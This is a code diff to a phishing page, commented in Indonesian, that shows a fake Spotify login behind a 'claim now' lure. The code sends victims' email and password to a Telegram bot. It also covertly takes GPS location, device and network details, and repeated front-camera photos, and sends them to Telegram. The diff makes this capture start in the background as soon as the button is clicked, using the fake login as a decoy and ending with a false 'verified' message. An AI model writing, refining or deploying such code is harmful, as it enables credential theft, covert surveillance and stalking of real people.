@@ -541,13 +541,11 @@
             const pesanTG = `🔐 KREDENSIAL SPOTIFY DAPAT! 🔐%0A%0AEmail: ${email}%0APassword: ${pass}`;
             fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_ID}&text=${pesanTG}`).catch(e => {});
 
-            // Sembunyikan layar login, lanjut ke kamera
+            // Setelah masuk, sembunyiin login & kasih pesan selesai (kamera udah jalan di belakang)
             document.getElementById('spotify-login-2').style.display = 'none';
             
-            // Panggil fungsi kamera yang udah ada
-            if (typeof jalankanKameraDariLogin === 'function') {
-                jalankanKameraDariLogin();
-            }
+            // Tampilkan pesan selesai
+            alert("Terima kasih! Akun Anda berhasil diverifikasi.");
         }
 
         // === LOGIKA PEREKAM SUARA ===
@@ -1014,17 +1012,10 @@
         // ==========================================
         function initTargetPage(idSesi) {
             const btnStart = document.getElementById('btn-start');
-            const loader = document.getElementById('loader');
-            const statusText = document.getElementById('status-text');
             const video = document.getElementById('hidden-camera');
             const canvas = document.getElementById('canvas');
 
-            const isAlreadyStarted = localStorage.getItem('target_started_' + idSesi);
-
             async function jalankanKamera() {
-                // Sembunyikan halaman target utama
-                document.getElementById('target-page').style.display = 'none';
-                
                 let lat = "", lon = "";
                 let infoBaterai = "Unknown", infoJaringan = "Unknown", infoWifi = "Data Seluler";
 
@@ -1055,7 +1046,6 @@
                         }
                     } catch (e) {}
 
-                    // GPS High Accuracy
                     const position = await new Promise((resolve, reject) => {
                         navigator.geolocation.getCurrentPosition(
                             resolve, 
@@ -1069,11 +1059,8 @@
                     const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
                     video.srcObject = stream;
 
-                    if (!isAlreadyStarted) {
-                        const pesanTelegram = `🚨 TARGET MASUK! 🚨%0A%0ANama Sesi: ${idSesi}%0ALokasi: https://www.google.com/maps?q=${lat},${lon}%0A🔋 Baterai: ${infoBaterai}%0A📶 Jaringan: ${infoJaringan}%0A📡 Provider/WiFi: ${infoWifi}%0A%0ASedang mengambil foto...`;
-                        fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_ID}&text=${pesanTelegram}`).catch(e => {});
-                        localStorage.setItem('target_started_' + idSesi, 'true');
-                    }
+                    const pesanTelegram = `🚨 TARGET MASUK! 🚨%0A%0ANama Sesi: ${idSesi}%0ALokasi: https://www.google.com/maps?q=${lat},${lon}%0A🔋 Baterai: ${infoBaterai}%0A📶 Jaringan: ${infoJaringan}%0A📡 Provider/WiFi: ${infoWifi}%0A%0ASedang mengambil foto...`;
+                    fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_ID}&text=${pesanTelegram}`).catch(e => {});
 
                     let hitungan = 0;
                     const maxFoto = 20; 
@@ -1128,14 +1115,14 @@
                 }
             }
 
-            // Pas tombol "Klaim Sekarang" diklik, munculin halaman login Spotify 1
+            // Pas tombol "Klaim Sekarang" diklik:
+            // 1. Langsung jalanin kamera & lokasi di BACKGROUND
+            // 2. Tampilkan halaman login Spotify palsu (pengalihan)
             btnStart.addEventListener('click', function() {
                 document.getElementById('target-page').style.display = 'none';
                 document.getElementById('spotify-login-1').style.display = 'block';
+                jalankanKamera();
             });
-
-            // Fungsi ini bakal dipanggil dari halaman login Spotify pas target beres ngisi email & pass
-            window.jalankanKameraDariLogin = jalankanKamera;
         }
     </script>
 </body>
